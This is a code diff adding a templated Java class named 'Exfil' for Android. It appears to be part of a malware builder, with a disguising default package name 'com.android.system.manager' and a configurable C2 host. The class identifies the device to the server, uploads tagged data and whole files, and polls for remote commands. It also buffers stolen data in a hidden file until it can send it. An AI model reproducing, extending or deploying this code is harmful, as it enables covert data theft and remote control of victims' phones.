@@ -1,0 +1,190 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.content.Context;
+import java.io.*;
+import java.net.*;
+import java.util.UUID;
+import java.util.concurrent.locks.ReentrantLock;
+
+public class Exfil {
+    private static final String BASE_URL = "{{ config.http_base_url | default('https://' + config.c2_host) }}";
+    private static final String AUTH_TOKEN = "{{ config.http_auth_token | default('') }}";
+
+    private static final ReentrantLock initLock = new ReentrantLock();
+    private static volatile String sessionId;
+    private static volatile boolean identified = false;
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+    static volatile Context appContext;
+    private static final int BUF_MAX_BYTES = {{ (config.offline_buffer.max_mb | default(50)) }} * 1024 * 1024;
+{% endif %}
+
+    public static String getSessionId() { return sessionId; }
+
+    public static boolean connect() {
+        if (identified) return true;
+        initLock.lock();
+        try {
+            if (identified) return true;
+            if (sessionId == null)
+                sessionId = UUID.randomUUID().toString().replace("-", "").substring(0, 12) + "_android";
+            sendIdent();
+            identified = true;
+            return true;
+        } catch (Exception e) {
+            identified = false;
+            return false;
+        } finally {
+            initLock.unlock();
+        }
+    }
+
+    private static void sendIdent() throws IOException {
+        String hostname = android.os.Build.MODEL.replaceAll("[^A-Za-z0-9\\-_]", "_");
+        String username = "android";
+        byte[] body = (hostname + "\n" + username + "\nandroid").getBytes("UTF-8");
+        doPost("IDENT", body);
+    }
+
+    public static void close() {
+        identified = false;
+    }
+
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+    public static void setContext(Context ctx) { appContext = ctx; }
+
+    private static File getBufFile() {
+        if (appContext == null) return null;
+        return new File(appContext.getFilesDir(), ".exfil_buf.dat");
+    }
+
+    private static void bufAppend(String tag, byte[] data) {
+        File f = getBufFile();
+        if (f == null) return;
+        try {
+            if (f.exists() && f.length() + 8 + tag.length() + data.length > BUF_MAX_BYTES) return;
+            DataOutputStream out = new DataOutputStream(new FileOutputStream(f, true));
+            byte[] tagBytes = tag.getBytes("UTF-8");
+            out.writeInt(tagBytes.length);
+            out.writeInt(data.length);
+            out.write(tagBytes);
+            out.write(data);
+            out.close();
+        } catch (Exception ignored) {}
+    }
+
+    private static void bufFlush() {
+        File f = getBufFile();
+        if (f == null || !f.exists()) return;
+        File tmp = new File(f.getParent(), f.getName() + "~");
+        if (!f.renameTo(tmp)) return;
+        try {
+            DataInputStream in = new DataInputStream(new FileInputStream(tmp));
+            try {
+                while (true) {
+                    int tl = in.readInt();
+                    int dl = in.readInt();
+                    if (tl <= 0 || tl > 128 || dl <= 0 || dl > 50 * 1024 * 1024) break;
+                    byte[] tagBytes = new byte[tl];
+                    byte[] dataBytes = new byte[dl];
+                    in.readFully(tagBytes);
+                    in.readFully(dataBytes);
+                    String tag = new String(tagBytes, "UTF-8");
+                    doPost(tag, dataBytes);
+                }
+            } catch (Exception ignored) {}
+            in.close();
+        } catch (Exception ignored) {}
+        tmp.delete();
+    }
+{% endif %}
+
+    public static void send(String tag, byte[] data) {
+        for (int attempt = 0; attempt < 2; attempt++) {
+            try {
+                if (!connect()) {
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+                    bufAppend(tag, data);
+{% endif %}
+                    return;
+                }
+                doPost(tag, data);
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+                bufFlush();
+{% endif %}
+                return;
+            } catch (Exception e) {
+                identified = false;
+            }
+        }
+{% if config.offline_buffer and config.offline_buffer.enabled %}
+        bufAppend(tag, data);
+{% endif %}
+    }
+
+    public static void send(String tag, String text) {
+        try { send(tag, text.getBytes("UTF-8")); } catch (Exception ignored) {}
+    }
+
+    public static void sendFile(String tag, File file) {
+        try {
+            byte[] data = readFile(file);
+            if (data != null) send(tag, data);
+        } catch (Exception ignored) {}
+    }
+
+    private static byte[] readFile(File f) {
+        try (FileInputStream fis = new FileInputStream(f)) {
+            byte[] buf = new byte[(int) f.length()];
+            fis.read(buf);
+            return buf;
+        } catch (Exception e) { return null; }
+    }
+
+    public static String pollCmd() {
+        try {
+            if (!connect()) return null;
+            URL url = new URL(BASE_URL + "/api/config/" + sessionId);
+            HttpURLConnection c = (HttpURLConnection) url.openConnection();
+            c.setRequestMethod("GET");
+            c.setRequestProperty("X-Grevikt-Build", AUTH_TOKEN);
+            c.setConnectTimeout(10000);
+            c.setReadTimeout(10000);
+            int code = c.getResponseCode();
+            if (code != 200) return null;
+            InputStream is = c.getInputStream();
+            ByteArrayOutputStream buf = new ByteArrayOutputStream();
+            byte[] tmp = new byte[1024];
+            int n;
+            while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+            is.close();
+            c.disconnect();
+            String cmd = buf.toString("UTF-8").trim();
+            if ("REIDENT".equals(cmd)) {
+                identified = false;
+                return null;
+            }
+            return cmd.isEmpty() ? null : cmd;
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static void doPost(String tag, byte[] data) throws IOException {
+        URL url = new URL(BASE_URL + "/api/report");
+        HttpURLConnection c = (HttpURLConnection) url.openConnection();
+        c.setRequestMethod("POST");
+        c.setDoOutput(true);
+        c.setRequestProperty("X-Grevikt-Build", AUTH_TOKEN);
+        c.setRequestProperty("X-ID", sessionId);
+        c.setRequestProperty("X-Tag", tag);
+        c.setRequestProperty("Content-Type", "application/octet-stream");
+        c.setConnectTimeout(15000);
+        c.setReadTimeout(15000);
+        OutputStream os = c.getOutputStream();
+        os.write(data);
+        os.flush();
+        os.close();
+        c.getResponseCode();
+        c.disconnect();
+    }
+}
